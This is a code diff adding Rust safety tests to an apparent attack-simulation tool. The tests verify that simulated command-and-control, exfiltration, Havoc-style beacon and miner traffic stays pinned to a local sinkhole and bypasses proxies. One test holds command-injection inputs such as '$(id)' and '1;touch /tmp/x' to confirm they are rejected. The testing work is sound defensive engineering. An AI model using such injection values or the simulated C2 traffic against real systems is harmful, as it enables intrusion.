+    /// A domain nobody on the project owns is only ever asked for at the
+    /// sinkhole, whether or not /etc/hosts could be changed.
+    #[test]
+    fn an_unowned_domain_is_pinned_to_the_sinkhole() {
+        for domain in UNOWNED_DOMAINS {
+            let args = plain_curl_args(domain, "192.0.2.9", 3);
+            let pin = args.iter().position(|a| a == "--resolve").map(|at| args[at + 1].clone());
+            assert_eq!(pin, Some(format!("{domain}:80:192.0.2.9")));
+            assert_eq!(args.last(), Some(&format!("http://{domain}")));
+        }
+        assert!(!plain_curl_args("q9.t1071.signalbench.sigre.xyz", "192.0.2.9", 3).contains(&"--resolve".to_string()));
+        // every curl of T1071-IOC-HTTP is the one that uses no proxy, and
+        // none posts a file with -d; both techniques with made-up HTTPS
+        // names use the client that uses none
+        let source = include_str!("command_and_control.rs");
+        let http = source.split("impl AttackTechnique for SuspiciousDomainsHttp {").nth(1).unwrap();
+        let http = http.split("pub struct SuspiciousDomainsStratum {}").next().unwrap();
+        assert_eq!(http.matches("sinkhole_curl()").count(), 10);
+        assert!(!http.contains("Command::new(\"curl\")") && !http.contains("\"-d\""));
+        for code in [source, include_str!("sharepoint_exfil.rs")] {
+            let code = code.split("#[cfg(test)]").next().unwrap();
+            assert!(code.contains("sinkhole_client(&["));
+            assert!(code.matches("Client::builder()").count() <= 1);
+        }
+    }
+
+    /// Everything a listener's one connection sends in its first moments.
+    fn received(listener: &std::net::TcpListener) -> Option<Vec<u8>> {
+        use std::io::Read;
+        listener.set_nonblocking(true).unwrap();
+        let (mut stream, _) = listener.accept().ok()?;
+        stream.set_nonblocking(false).unwrap();
+        stream.set_read_timeout(Some(std::time::Duration::from_millis(500))).unwrap();
+        let mut got = Vec::new();
+        let mut buf = [0u8; 4096];
+        while let Ok(n @ 1..) = stream.read(&mut buf) {
+            got.extend_from_slice(&buf[..n]);
+        }
+        Some(got)
+    }
+
+    const PROXY_TEST_PORT: &str = "SIGNALBENCH_PROXY_TEST_PORT";
+
+    /// The child of the test below, in whose environment there is a proxy.
+    #[tokio::test]
+    #[ignore = "started by the test below in a child process"]
+    async fn proxy_child() {
+        let Ok(port) = std::env::var(PROXY_TEST_PORT) else {
+            return;
+        };
+        let name = "signalbench-0.sharepoint.com";
+        let client = sinkhole_client(&[name], "127.0.0.1:1".parse().unwrap(), Duration::from_secs(2)).unwrap();
+        client.get(format!("https://{name}:{port}/")).send().await.unwrap_err();
+        let args = plain_curl_args("signalbench.onion.link", "127.0.0.1", 1);
+        sinkhole_curl().args(args).output().await.unwrap();
+        // and the proxy is there for a curl that does use one
+        Command::new("curl").args(["-s", "--max-time", "1", "http://control.invalid/"]).output().await.unwrap();
+    }
+
+    /// With https_proxy set -- /etc/environment on many a server -- the names
+    /// were the proxy's to resolve: *.sharepoint.com was Microsoft's.
+    #[test]
+    fn a_proxy_never_gets_the_sinkholes_traffic() {
+        let proxy = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        let sinkhole = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        let mut child = crate::utils::subprocess::StdCommand::new(std::env::current_exe().unwrap());
+        child
+            .args(["--exact", "techniques::command_and_control::safety_tests::proxy_child", "--ignored"])
+            .env(PROXY_TEST_PORT, sinkhole.local_addr().unwrap().port().to_string())
+            .env_remove("no_proxy")
+            .env_remove("NO_PROXY");
+        for name in ["http_proxy", "https_proxy", "HTTPS_PROXY", "all_proxy", "ALL_PROXY"] {
+            child.env(name, format!("http://{}", proxy.local_addr().unwrap()));
+        }
+        let out = child.output().unwrap();
+        assert!(out.status.success(), "{}", String::from_utf8_lossy(&out.stdout));
+        let hello = received(&sinkhole).expect("the client went to the sinkhole");
+        assert_eq!(hello[0], 0x16, "a TLS handshake");
+        assert!(hello.windows(28).any(|w| w == b"signalbench-0.sharepoint.com"), "with its SNI");
+        let proxied = received(&proxy).expect("the control went through the proxy");
+        assert!(proxied.starts_with(b"GET http://control.invalid/"), "{}", String::from_utf8_lossy(&proxied));
+        assert_eq!(received(&proxy), None, "nothing else did");
+    }
+
+    /// `curl -d @file` left out NUL, CR and LF: seven of Havoc's sixteen
+    /// bytes arrived, and the magic at offset 1 instead of 4.
+    #[tokio::test]
+    async fn a_binary_body_arrives_whole() {
+        let listener = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        let body = b"\x00\x00\x00\x0c\xde\xad\xbe\xef\x00\x00\x00\x20\r\n\x00\x01";
+        let mut file = tempfile::NamedTempFile::new().unwrap();
+        file.write_all(body).unwrap();
+        let url = format!("http://{}/", listener.local_addr().unwrap());
+        sinkhole_curl()
+            .args(["-s", "--max-time", "1", "-X", "POST"])
+            .args(body_from_file(file.path().to_str().unwrap()))
+            .arg(&url)
+            .output()
+            .await
+            .unwrap();
+        let got = received(&listener).unwrap();
+        assert!(got.ends_with(body), "{got:?}");
+        assert!(String::from_utf8_lossy(&got).contains("Content-Length: 16\r\n"));
+    }
+
+    /// The ports go into command lines a root shell reads.
+    #[tokio::test]
+    async fn knock_ports_are_numbers() {
+        assert_eq!(knock_port_list("1337, 31337,8080").unwrap(), [1337, 31337, 8080]);
+        for bad in ["22;id", "$(id)", "0", "65536", "", "1337,,x"] {
+            assert!(knock_port_list(bad).is_err(), "{bad}");
+        }
+        let t = TrafficSignaling {};
+        assert!(t.execute(&config(&[("knock_ports", "1;touch /tmp/x")]), true).await.is_err());
+    }
+}
+
+#[cfg(test)]
+mod stratum_identity_tests {
+    use super::*;
+
+    #[test]
+    fn the_miner_names_this_release() {
+        let agent = format!("\"signalbench/{}\"", env!("CARGO_PKG_VERSION"));
+        for message in [STRATUM_SUBSCRIBE, STRATUM_CLIENT_VERSION_RESPONSE] {
+            assert!(message.contains(&agent), "{message}");
+            assert!(message.ends_with('\n'));
+            serde_json::from_str::<serde_json::Value>(message.trim_end()).expect("one JSON-RPC line");
+        }
     }
 }
